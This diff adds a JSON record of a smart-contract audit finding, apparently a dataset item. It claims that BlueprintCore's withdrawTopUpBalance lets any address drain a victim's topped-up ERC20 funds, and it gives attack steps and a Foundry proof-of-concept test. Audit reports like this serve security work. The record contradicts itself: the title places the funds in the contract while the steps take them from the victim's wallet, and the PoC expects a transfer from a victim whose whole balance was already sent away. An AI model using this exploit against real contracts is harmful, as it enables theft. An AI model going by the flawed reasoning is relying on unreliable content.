@@ -1,0 +1,39 @@
+{
+ "report_id": "9006",
+ "claimed_severity": "High",
+ "title": "Missing access control in `withdrawTopUpBalance()` allows anyone to drain all user top-up funds held by BlueprintCore",
+ "target_contracts": [
+  "BlueprintCore",
+  "Payment"
+ ],
+ "target_functions": [
+  "userTopUp",
+  "payWithERC20"
+ ],
+ "preconditions": [
+  "Victim previously called userTopUp and holds a non-zero ERC20 allowance to the BlueprintV5/BlueprintCore contract",
+  "paymentAddressEnableMp[tokenAddress] is true for the token",
+  "userTopUpMp[victim][tokenAddress] is greater than or equal to the requested amount",
+  "Victim's residual allowance is at least the top-up amount"
+ ],
+ "attacker_capabilities": [
+  "any EOA",
+  "no whitelist, NFT, or worker registration required",
+  "ability to call withdrawTopUpBalance with an arbitrary fromAddress parameter"
+ ],
+ "attack_steps": [
+  "Victim calls userTopUp(tokenAddress, amount), transferring tokens to feeCollectionWalletAddress and crediting userTopUpMp[victim][tokenAddress] while leaving the ERC20 allowance in place",
+  "Attacker calls withdrawTopUpBalance(tokenAddress, amount, victim) supplying the victim as fromAddress",
+  "withdrawTopUpBalance reads userTopUpMp[victim][tokenAddress], confirms it is >= amount, and calls payWithERC20(tokenAddress, amount, victim, attacker)",
+  "Payment::payWithERC20 executes safeTransferFrom(victim, attacker, amount), succeeding because the victim's allowance is still live",
+  "Attacker repeats the call until the victim's allowance or balance is exhausted, since userTopUpMp is never decremented"
+ ],
+ "claimed_impact": "Any user who has topped up can have their full ERC20 balance (and any other tokens for which they left an allowance to the contract) stolen by an unprivileged attacker, and the credited balance is never decremented so the drain can be repeated.",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "// test/BlueprintV5.t.sol\ncontract WithdrawTopUpExploitTest is BlueprintTest {\n    function test_anyoneCanDrainTopUp() public {\n        address victim = address(0xBEEF);\n        address attacker = address(0xCAFE);\n\n        mockToken.mint(victim, 1_000e6);\n\n        vm.startPrank(victim);\n        mockToken.approve(address(blueprint), type(uint256).max);\n        blueprint.userTopUp(address(mockToken), 1_000e6);\n        vm.stopPrank();\n\n        assertEq(blueprint.userTopUpMp(victim, address(mockToken)), 1_000e6);\n\n        // Attacker withdraws the victim's credited balance to themselves.\n        vm.prank(attacker);\n        blueprint.withdrawTopUpBalance(address(mockToken), 1_000e6, victim);\n\n        assertEq(mockToken.balanceOf(attacker), 1_000e6);\n        // Accounting is never decremented, so the drain can be repeated.\n        assertEq(blueprint.userTopUpMp(victim, address(mockToken)), 1_000e6);\n    }\n}",
+ "report_functions": [
+  "payWithERC20",
+  "userTopUp"
+ ]
+}
